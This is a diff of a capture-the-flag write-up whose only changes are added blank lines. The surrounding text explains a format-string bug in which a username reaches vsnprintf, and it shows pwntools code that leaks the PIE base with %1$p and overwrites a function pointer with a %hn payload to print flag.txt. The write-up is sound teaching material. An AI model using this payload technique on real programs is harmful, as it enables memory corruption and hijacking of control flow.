@@ -31,6 +31,7 @@ checksec:
 3. Generate report -&gt; log(username, &amp;PTR_FUN) ; call [PTR_FUN]
 4. Exit</code></pre>
 </div>
+
 Globals:
 
 <div class="code">
@@ -38,6 +39,7 @@ Globals:
 0x104010  function pointer, initialised to 0x12e9 (FUN_001012e9)
 0x104080  action counter</code></pre>
 </div>
+
 `FUN_001012e9` only prints `[*] Report generated successfully.` The note
 feature allocates a stack buffer, reads into it, and throws it away, so it is
 dead code and not part of the solution.
@@ -55,6 +57,7 @@ The report path is the interesting one:
 001667  mov rax,[0x104010]      ; load function pointer
 00166e  call rax                ; call it</code></pre>
 </div>
+
 `FUN_001013f0` is a variadic logger:
 
 <div class="code">
@@ -63,6 +66,7 @@ The report path is the interesting one:
     printf(<span class="s">"[LOG] %s\n"</span>, buf);
 }</code></pre>
 </div>
+
 The `va_list` is built with `gp_offset = 8`, i.e. it skips `rdi` (the format
 string) and starts at `rsi`. So **positional argument 1 is the second
 argument of the call**, `&PTR_FUN_00104010` (`pie + 0x4010`).
@@ -75,6 +79,7 @@ function, `FUN_0010132a`, which does:
 fgets(buf, <span class="n">0x100</span>, f);
 fputs(buf, stdout);</code></pre>
 </div>
+
 It is never called anywhere.
 
 ## 3. Vulnerability Analysis
@@ -84,6 +89,7 @@ The username is used as a format string:
 <div class="code">
 <pre><code>log(username, &amp;PTR_FUN_00104010);   <span class="c">// username ends up in vsnprintf</span></code></pre>
 </div>
+
 That gives `%p`, `%s`, `%n` on attacker input. Two properties are enough:
 
 * `%1$p` prints `pie + 0x4010` — a direct PIE leak, because the first vararg
@@ -99,6 +105,7 @@ below the hidden flag printer:
 <pre><code>FUN_001012e9  -&gt; pie + 0x12e9   (prints "report generated")
 FUN_0010132a  -&gt; pie + 0x132a   (prints flag.txt)</code></pre>
 </div>
+
 So overwriting the low two bytes of the pointer turns "generate report" into
 "print the flag".
 
@@ -143,6 +150,7 @@ Proof of work:
             <span class="k">return</span> x
         i += <span class="n">1</span></code></pre>
 </div>
+
 Menu wrappers (all prompts are line-based, `fgets` + `atoi`):
 
 <div class="code">
@@ -155,6 +163,7 @@ Menu wrappers (all prompts are line-based, `fgets` + `atoi`):
     io.recvuntil(b<span class="s">'[LOG] '</span>)
     <span class="k">return</span> io.recvline().strip()</code></pre>
 </div>
+
 Leak and overwrite:
 
 <div class="code">
@@ -167,6 +176,7 @@ set_username((<span class="s">'%1$%dc%1$hn'</span> % val).encode())
 report()
 flag = io.recvline().strip()</code></pre>
 </div>
+
 ## 6. Final Exploit
 
 <div class="code">
@@ -232,6 +242,7 @@ io = start()
 <!-- -->
 io.interactive()</code></pre>
 </div>
+
 ## 7. Conclusion
 
 The challenge is a format-string bug with a very convenient argument. Because
